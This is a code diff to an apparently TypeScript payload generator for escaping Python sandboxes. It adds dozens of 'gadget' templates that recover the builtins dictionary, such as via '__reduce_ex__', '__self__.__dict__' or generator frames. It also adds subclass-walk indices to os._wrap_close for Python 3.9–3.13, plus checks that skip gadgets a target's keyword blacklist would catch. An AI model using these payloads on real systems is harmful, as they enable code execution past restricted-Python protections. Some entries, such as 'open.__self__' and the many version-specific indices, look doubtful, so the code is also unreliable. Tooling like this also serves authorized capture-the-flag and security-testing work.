@@ -21,6 +21,10 @@ function makeSubclassWalkGadget(
     priority,
     minPython,
     maxPython,
+    check: (limitations) => {
+      if (limitations.keywordBlacklist?.includes('__builtins__')) return false;
+      return true;
+    },
   };
 }
 
@@ -103,6 +107,60 @@ const subclassWalkVariantsExtra: Gadget[] = [
   makeSubclassWalkGadget(150, 3),
   makeSubclassWalkGadget(165, 3, undefined, undefined,
     'subclass walk to os._wrap_close at index 165'),
+
+  // More os._wrap_close range coverage for Python 3.9-3.13
+  makeSubclassWalkGadget(130, 3,
+    '3.9', '3.10',
+    'subclass walk to os._wrap_close at index 130 (Python 3.9-3.10)'),
+  makeSubclassWalkGadget(132, 3,
+    '3.9', '3.11',
+    'subclass walk to os._wrap_close at index 132 (Python 3.9-3.11)'),
+  makeSubclassWalkGadget(136, 3,
+    '3.10', '3.12',
+    'subclass walk to os._wrap_close at index 136 (Python 3.10-3.12)'),
+  makeSubclassWalkGadget(146, 3,
+    '3.11', '3.13',
+    'subclass walk to os._wrap_close at index 146 (Python 3.11-3.13)'),
+  makeSubclassWalkGadget(148, 3,
+    '3.12', undefined,
+    'subclass walk to os._wrap_close at index 148 (Python 3.12+)'),
+  makeSubclassWalkGadget(152, 3,
+    '3.10', '3.13',
+    'subclass walk to os._wrap_close at index 152 (Python 3.10-3.13)'),
+
+  // More catch_warnings / warnings range
+  makeSubclassWalkGadget(63, 4,
+    undefined, undefined,
+    'subclass walk to warnings.catch_warnings at index 63'),
+  makeSubclassWalkGadget(68, 4,
+    '3.9', '3.11',
+    'subclass walk at index 68 (Python 3.9-3.11)'),
+  makeSubclassWalkGadget(73, 4,
+    '3.10', '3.13',
+    'subclass walk at index 73 (Python 3.10-3.13)'),
+  makeSubclassWalkGadget(78, 4,
+    '3.11', undefined,
+    'subclass walk at index 78 (Python 3.11+)'),
+
+  // More _sitebuiltins / upper range
+  makeSubclassWalkGadget(183, 4,
+    '3.9', '3.12',
+    'subclass walk at index 183 (_sitebuiltins range, Python 3.9-3.12)'),
+  makeSubclassWalkGadget(188, 4,
+    '3.10', '3.13',
+    'subclass walk at index 188 (_sitebuiltins range, Python 3.10-3.13)'),
+  makeSubclassWalkGadget(192, 4,
+    '3.11', undefined,
+    'subclass walk at index 192 (_sitebuiltins range, Python 3.11+)'),
+  makeSubclassWalkGadget(198, 4,
+    '3.9', '3.13',
+    'subclass walk at index 198 (_sitebuiltins range, Python 3.9-3.13)'),
+  makeSubclassWalkGadget(205, 4,
+    '3.10', undefined,
+    'subclass walk at index 205 (Python 3.10+)'),
+  makeSubclassWalkGadget(215, 4,
+    '3.11', '3.13',
+    'subclass walk at index 215 (Python 3.11-3.13)'),
 ];
 
 // ---------------------------------------------------------------------------
@@ -127,6 +185,15 @@ export const builtinsGadgets: Gadget[] = [
     requires: {},
     template: '(a for a in ()).gi_frame.f_back.f_builtins',
     priority: 4,
+  },
+  {
+    id: 'builtins_gen_async_frame',
+    description: '(await _ for _ in ()).ag_frame.f_builtins — async generator frame builtins',
+    produces: 'builtins',
+    requires: {},
+    template: '(await _ for _ in ()).ag_frame.f_builtins',
+    priority: 3,
+    minPython: '3.9',
   },
   {
     id: 'builtins_id_self',
@@ -178,6 +245,30 @@ export const builtinsGadgets: Gadget[] = [
     requires: {},
     template: '().__reduce_ex__(2)[0].__init__.__globals__[\'__builtins__\']',
     priority: 4,
+  },
+  {
+    id: 'builtins_reduce_ex_list',
+    description: '[].__reduce_ex__(2)[0].__builtins__ — builtins via list reduce_ex',
+    produces: 'builtins',
+    requires: {},
+    template: '[].__reduce_ex__(2)[0].__builtins__',
+    priority: 5,
+    check: (limitations) => {
+      if (limitations.keywordBlacklist?.includes('__builtins__')) return false;
+      return true;
+    },
+  },
+  {
+    id: 'builtins_reduce_ex_str',
+    description: "''.__reduce_ex__(2)[0].__builtins__ — builtins via string reduce_ex",
+    produces: 'builtins',
+    requires: {},
+    template: "''.__reduce_ex__(2)[0].__builtins__",
+    priority: 6,
+    check: (limitations) => {
+      if (limitations.keywordBlacklist?.includes('__builtins__')) return false;
+      return true;
+    },
   },
 
   // === Additional self-contained builtins (no deps) ===
@@ -253,12 +344,82 @@ export const builtinsGadgets: Gadget[] = [
     template: 'sum.__self__.__dict__',
     priority: 4,
   },
+  {
+    id: 'builtins_open_self',
+    description: 'open.__self__.__dict__ — builtins dict via open function',
+    produces: 'builtins',
+    requires: {},
+    template: 'open.__self__.__dict__',
+    priority: 2,
+  },
+  {
+    id: 'builtins_getattr_self',
+    description: 'getattr.__self__.__dict__ — builtins dict via getattr function',
+    produces: 'builtins',
+    requires: {},
+    template: 'getattr.__self__.__dict__',
+    priority: 3,
+  },
+  {
+    id: 'builtins_type_self',
+    description: 'type.__self__.__dict__ — builtins dict via type function',
+    produces: 'builtins',
+    requires: {},
+    template: 'type.__self__.__dict__',
+    priority: 4,
+  },
+  {
+    id: 'builtins_iter_self',
+    description: 'iter.__self__.__dict__ — builtins dict via iter function',
+    produces: 'builtins',
+    requires: {},
+    template: 'iter.__self__.__dict__',
+    priority: 4,
+  },
+  {
+    id: 'builtins_all_self',
+    description: 'all.__self__.__dict__ — builtins dict via all function',
+    produces: 'builtins',
+    requires: {},
+    template: 'all.__self__.__dict__',
+    priority: 5,
+  },
+  {
+    id: 'builtins_any_self',
+    description: 'any.__self__.__dict__ — builtins dict via any function',
+    produces: 'builtins',
+    requires: {},
+    template: 'any.__self__.__dict__',
+    priority: 5,
+  },
+  {
+    id: 'builtins_callable_self',
+    description: 'callable.__self__.__dict__ — builtins dict via callable function',
+    produces: 'builtins',
+    requires: {},
+    template: 'callable.__self__.__dict__',
+    priority: 5,
+  },
 
   // === Subclass walk (requires class_obj) ===
   ...subclassWalkVariants,
 
   // === Additional subclass walk variants ===
   ...subclassWalkVariantsExtra,
+
+  // New version-specific indices for Python 3.12/3.13
+  makeSubclassWalkGadget(162, 4, '3.12', '3.13',
+    'subclass walk at index 162 (Python 3.12-3.13)'),
+  makeSubclassWalkGadget(168, 4, '3.13', undefined,
+    'subclass walk at index 168 (Python 3.13+)'),
+  makeSubclassWalkGadget(175, 4, '3.12', '3.13',
+    'subclass walk at index 175 (Python 3.12-3.13)'),
+  makeSubclassWalkGadget(222, 4, '3.13', undefined,
+    'subclass walk at index 222 (Python 3.13+)'),
+  makeSubclassWalkGadget(228, 4, '3.13', undefined,
+    'subclass walk at index 228 (Python 3.13+)'),
+  makeSubclassWalkGadget(235, 4, '3.12', '3.13',
+    'subclass walk at index 235 (Python 3.12-3.13)'),
 
   // === type.__subclasses__ (requires type_obj) ===
   {
